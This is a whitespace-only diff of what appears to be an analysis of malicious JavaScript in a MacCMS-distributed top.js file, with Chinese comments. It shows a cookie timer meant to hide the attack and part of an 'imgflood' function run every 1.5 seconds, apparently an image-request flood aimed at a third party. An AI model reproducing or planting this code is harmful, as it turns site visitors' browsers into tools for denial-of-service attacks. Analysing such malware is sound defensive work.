@@ -38,6 +38,8 @@ http://union.maccms.la/html/top.js
     `date['setTime']((date['getTime']() + (30 * 60) * (1000))),`
         `document['cookie'] = (name + '=' + escape(value)) + (';path=/;expires=') + date['toGMTString']();`
 `}`
+
+
 `//这里开始写调用缓存时间 防止被发现目的为了隐藏攻击`
 
 
@@ -63,11 +65,11 @@ http://union.maccms.la/html/top.js
     `), msck(ek, '1'), setInterval(imgflood, 1500));`
 `}`
 
+
 `//这是很常见的js 攻击手法 虽然做了referer重置但依然有浏览器不支持这种调用方式被我们抓出了日志`
 
 
 `function imgflood() {`
-
 
     `rr = parseFloat(rr) + 1;`
     `var img1 = new Image();`
